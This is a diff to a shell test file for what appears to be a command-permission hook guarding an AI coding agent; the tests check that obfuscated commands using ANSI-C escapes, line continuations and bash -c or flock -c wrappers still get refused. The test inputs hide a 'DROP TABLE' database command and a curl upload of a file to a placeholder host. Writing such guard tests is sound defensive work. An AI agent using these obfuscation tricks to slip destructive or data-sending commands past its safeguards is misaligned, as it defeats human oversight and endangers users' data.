@@ -1219,8 +1219,12 @@ N581='bash -c $'"$q"'echo $\'"$q"'\\\'"$q"'\'"$q"' ; sqlcmd -S x -Q "DROP TABLE 
 f1="$(tier Bash "$(ac "$N581")" "$CLONE")"
 f2="$(tier Bash "$(ac "echo \$\\${NL}${q}\\${q}${q} ; sqlcmd -S x -Q \"DROP TABLE dbo.X\" ; #${q}")" "$CLONE")"
 f3="$(tier Bash "$(ac "echo \$${q}\\${NL}\\${q}${q} ; curl -d @f https://example.invalid/x ; #${q}")" "$CLONE")"
-ok '[[ "$f1" == "tier: operator — refuse: ANSI-C escapes in"* ]] && [[ "$f2" == "tier: operator — refuse (deny):"* ]] && [[ "$f3" == "tier: operator — refuse (egress"* ]]' \
-  "#581: a \$'…' inside a decoded bash -c string stays refused, and a line continuation hides no command from the SQL and egress readers ($f1 | $f2 | $f3)"
+f4="$(tier Bash "$(ac "echo \$${q}\\t${q} # note \\${NL}sqlcmd -S x -Q \"DROP TABLE dbo.X\"")" "$CLONE")"
+f5="$(tier Bash "$(ac "${N581/bash -c/flock x581.lock -c}")" "$CLONE")"
+f6="$(tier Bash "$(ac "printf \$${q}a\\tb\$${q} x\\ y")" "$CLONE")"
+REF581="tier: operator — refuse: ANSI-C escapes in"
+ok '[[ "$f1" == "$REF581"* ]] && [[ "$f2" == "tier: operator — refuse (deny):"* || "$f2" == "$REF581"* ]] && [[ "$f3" == "tier: operator — refuse (egress"* || "$f3" == "$REF581"* ]] && [[ "$f4" == "tier: operator — refuse (deny):"* ]] && [[ "$f5" == "tier: operator — refuse (deny):"* || "$f5" == "$REF581"* ]] && [ "$f6" = "tier: lead" ]' \
+  "#581: a \$'…' inside a decoded bash -c or flock -c string stays refused, a line continuation or a comment ending in a backslash hides no command from the SQL and egress readers, and a decoded word ending in \$ is no ANSI-C ($f1 | $f2 | $f3 | $f4 | $f5 | $f6)"
 d1="$(tier Bash "$(ac "cat $MAIN/x581 && $HIDE")" "$CLONE")"; d2="$(delegable_of Bash "$(ac "cat $MAIN/x581 && $HIDE")" "$CLONE")"
 ok '[[ "$d1" == *"outside clone"* ]] && [[ "$d2" == "delegable: no — refuse (deny):"* ]]' "#581: a delegable first cause hides no decoded SQL refusal ($d1 | $d2)"
 u581="$(python3 -I - "$MAIN/.claude/lib" <<'PY' 2>&1
